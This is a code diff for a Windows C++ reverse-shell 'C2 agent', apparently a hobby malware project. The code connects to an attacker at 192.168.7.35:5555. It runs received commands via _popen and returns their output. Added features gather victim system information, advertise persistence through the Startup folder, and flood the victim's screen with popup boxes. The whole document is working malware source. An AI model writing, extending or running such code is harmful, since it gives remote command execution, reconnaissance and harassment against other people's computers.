@@ -3,11 +3,20 @@
 #include <windows.h>
 #include <cstdio>
 #include <cstring>
+#include <random>
+#include <thread>
+#include <string>
+#include <winternl.h>
+#include <chrono>
+#include <shlobj.h>
 
+#pragma comment(lib, "Shell32.lib")
 #pragma comment(lib, "ws2_32.lib")
+
 using namespace std;
 
 string returnPrompt();
+void messagesFlood(string msg, int count);
 
 int main() {
     WSADATA wsaData;
@@ -23,11 +32,41 @@ int main() {
     sockaddr_in serverAddr;
     serverAddr.sin_family = AF_INET;
     serverAddr.sin_port = htons(5555);
-    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.34");
+    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.35");
 
     if (connect(sock, (sockaddr*)&serverAddr, sizeof(serverAddr)) != 0) {
         return 1;
     }
+
+    string red = "\033[1;31m";
+    string green = "\033[1;32m";
+    string yellow = "\033[1;33m";
+    string blue = "\033[1;34m";
+    string cyan = "\033[1;36m";
+    string reset = "\033[0m";
+
+    string banner = "\r\n";
+    banner += cyan + "=======================================================\r\n";
+    banner += red + "   _____ _    _ ______ ______ _   _ \r\n";
+    banner += red + "  / ____| |  | |  ____|  ____| \\ | |\r\n";
+    banner += red + " | |    | |__| | |__  | |__  |  \\| |\r\n";
+    banner += red + " | |    |  __  |  __| |  __| | . ` |\r\n";
+    banner += red + " | |____| |  | | |____| |____| |\\  |\r\n";
+    banner += red + "  \\_____|_|  |_|______|______|_| \\_|\r\n";
+    banner += cyan + "=======================================================\r\n";
+    banner += yellow + "[!] Custom Rshell C2 Agent Framework\r\n";
+    banner += green + "[+] Connection established successfully!\r\n";
+    banner += cyan + "-------------------------------------------------------\r\n";
+    banner += blue + "[ COMMAND PANEL ]\r\n";
+    banner += reset + "sysinfo    - Gather victim system information\r\n";
+    banner += reset + "persist    - Copy agent to Startup folder\r\n";
+    banner += reset + "popup      - Spawn a MessageBox on victim. args: (string msg)\r\n";
+    banner += reset + "popflood   - Flood the screen with popups. args: (string msg, int count)\r\n";
+    banner += reset + "exit       - Terminate the connection\r\n";
+    banner += yellow + "[!] also acts as a regular reverse shell\r\n";
+    banner += cyan + "=======================================================\r\n\r\n" + reset;
+    
+    send(sock, banner.c_str(), banner.length(), 0);
 
     string initialPrompt = returnPrompt();
     send(sock, initialPrompt.c_str(), initialPrompt.length(), 0);
@@ -99,7 +138,7 @@ int main() {
 
             MessageBoxA(NULL, textFromAttacker.c_str(), NULL, MB_ABORTRETRYIGNORE);
             
-            string msg = "[+] Popup executed on victim!\r\n";
+            string msg = "[+] popup executed on victim!\r\n";
             send(sock, msg.c_str(), msg.length(), 0);
             
             string prompt = returnPrompt();
@@ -107,24 +146,143 @@ int main() {
             continue; 
         }
 
+        if (cleanCommand.rfind("popflood ", 0) == 0) {
+            string args = cleanCommand.substr(9); 
+            
+            size_t lastSpace = args.find_last_of(' ');
+            
+            string msg;
+            int count = 0;
+
+            if (lastSpace != string::npos) {
+                msg = args.substr(0, lastSpace);
+                string countStr = args.substr(lastSpace + 1);
+                
+                try {
+                    count = stoi(countStr);
+                } catch (...) {
+                    count = 1; 
+                }
+            } else {
+                msg = args;
+                count = 1; 
+            }
+
+            std::thread myThread(messagesFlood, msg, count);
+            myThread.detach(); 
+            
+            string floodSuccess = "[+] flood is being performed on target!\r\n";
+            string prompt = returnPrompt();
+            send(sock, floodSuccess.c_str(), floodSuccess.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;
+        }
+
+        if (cleanCommand == "sysinfo") {
+            char pcName[256];
+            char userName[256];
+            char domainName[256];
+            string prompt = returnPrompt();
+            string osVersion = "unknown";
+            BOOL isAdmin = IsUserAnAdmin();
+            RTL_OSVERSIONINFOW osInfo;
+            DWORD pcnSize = sizeof(pcName);
+            DWORD pcuSize = sizeof(userName);
+            DWORD domSize = sizeof(domainName);
+            osInfo.dwOSVersionInfoSize = sizeof(OSVERSIONINFOA);
+
+            GetComputerNameA(pcName, &pcnSize);
+            GetUserNameA(userName, &pcuSize);
+            GetComputerNameExA(ComputerNameDnsDomain, domainName, &domSize);
+
+            osInfo.dwOSVersionInfoSize = sizeof(RTL_OSVERSIONINFOW);
+
+            typedef LONG (WINAPI* RtlGetVersionPtr)(PRTL_OSVERSIONINFOW);
+            RtlGetVersionPtr RtlGetVersion = (RtlGetVersionPtr)GetProcAddress(GetModuleHandleA("ntdll.dll"), "RtlGetVersion");
+
+            if (RtlGetVersion != nullptr) {
+                if (RtlGetVersion(&osInfo) == 0) {
+                    osVersion = to_string(osInfo.dwMajorVersion) + "." + to_string(osInfo.dwBuildNumber);
+                    
+                    if (osInfo.dwBuildNumber >= 22000) {
+                        osVersion += " (Windows 11)";
+                    } else {
+                        osVersion += " (Windows 10)";
+                    }
+                }
+            }
+
+            string domainStr = string(domainName);
+
+            if (domainStr.empty()) {
+                domainStr = "None";
+            }
+            
+            string result = "\r\n[+] --- SYSTEM INFO ---\r\n";
+            result += " + Hostname - " + string(pcName) + "\r\n";
+            result += " + Username - " + string(userName) + "\r\n";
+            result += " + Domain   - " + domainStr + "\r\n";
+            result += " + OSVSN    - " + string(osVersion) + "\r\n";
+            result += " + isAdmin  - " + string(isAdmin ? "true" : "false") + "\r\n";
+            result += " ---------------------\r\n\r\n";
+
+            send(sock, result.c_str(), result.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;
+        }
+
         FILE* pipe = _popen(commandBuffer, "r");
         if (pipe != NULL) {
             char outputBuffer[1024];
-            
+
             while (fgets(outputBuffer, sizeof(outputBuffer), pipe) != NULL) {
                 send(sock, outputBuffer, strlen(outputBuffer), 0);
             }
-            
+
             _pclose(pipe);
-            
+
             string prompt = returnPrompt();
             send(sock, prompt.c_str(), prompt.length(), 0);
         }
+
     }
 
     closesocket(sock);
     WSACleanup();
     return 0;
+}
+
+void messagesFlood(string msg, int count) {
+    
+    int screenWidth = GetSystemMetrics(SM_CXSCREEN);
+    int screenHeight = GetSystemMetrics(SM_CYSCREEN);
+
+    std::random_device rd;
+    std::mt19937 gen(rd());
+    std::uniform_int_distribution<> distX(0, screenWidth);
+    std::uniform_int_distribution<> distY(0, screenHeight);
+
+    for (int i = 0; i < count; i++) {
+        
+        int randomX = distX(gen);
+        int randomY = distY(gen);
+
+        string uniqueTitle = "Error_" + to_string(i);
+
+        std::thread boxThread([msg, uniqueTitle]() {
+            MessageBoxA(NULL, msg.c_str(), uniqueTitle.c_str(), MB_OK);
+        });
+
+        boxThread.detach();
+
+        std::this_thread::sleep_for(std::chrono::milliseconds(10));
+
+        HWND hwnd = FindWindowA(NULL, uniqueTitle.c_str());
+
+        if (hwnd != NULL) {
+            SetWindowPos(hwnd, NULL, randomX, randomY, 0, 0, SWP_NOSIZE | SWP_NOZORDER | SWP_SHOWWINDOW);
+        }
+    }
 }
 
 string returnPrompt() {
